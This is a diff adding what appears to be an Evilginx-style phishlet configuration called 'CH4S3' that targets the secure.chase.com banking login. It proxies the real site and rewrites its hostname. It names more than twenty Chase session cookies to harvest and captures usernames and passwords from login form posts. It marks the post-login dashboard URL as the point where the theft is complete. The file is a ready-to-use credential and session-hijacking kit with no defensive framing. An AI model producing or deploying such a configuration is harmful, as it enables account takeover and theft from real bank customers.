@@ -1,0 +1,30 @@
+name: 'CH4S3'
+author: 'R3C0N'
+min_ver: '3.2.0'
+
+proxy_hosts:
+  - { phish_sub: '', orig_sub: '', domain: 'secure.chase.com', session: true, is_landing: true }
+
+sub_filters:
+  - { triggers_on: 'secure.chase.com', orig_sub: '', domain: 'secure.chase.com', search: 'secure\.chase\.com', replace: '{hostname}', mimes: ['text/html', 'application/javascript', 'text/css', 'application/json', 'image/x-icon', 'text/plain', 'application/xml'] }
+
+auth_tokens:
+  - domain: '.chase.com'
+    keys: ['AKA_A2', 'akaalb_secure_chase_com', 'AMCV_EA673DFC5A2F19060A495C9C@AdobeOrg', 'dfs_did', 'dfs_E_1', 'dfs_E_4', 'dfs_E_5', 'dfs_E_6', 'dfs_E_7', 'dfs_E_8', 'dfs_F_5', 'dfs_F_6', 'dfs_F_7', 'dfs_sid', 'dps-pod-id', 'ig-ingress-cookie', 'NyJB5Jgn', 'PC_1_0', 'PIM-SESSION-ID', 's_vi', 'store~logon~source', 'store~logon~treatmentParameter', 'v1st']
+
+credentials:
+  username:
+    key: 'username'
+    search: '(.*)'
+    type: 'post'
+  password:
+    key: 'password'
+    search: '(.*)'
+    type: 'post'
+
+auth_urls:
+  - 'https://secure.chase.com/web/auth/dashboard'
+
+login:
+  domain: 'secure.chase.com'
+  path: '/web/auth/dashboard'
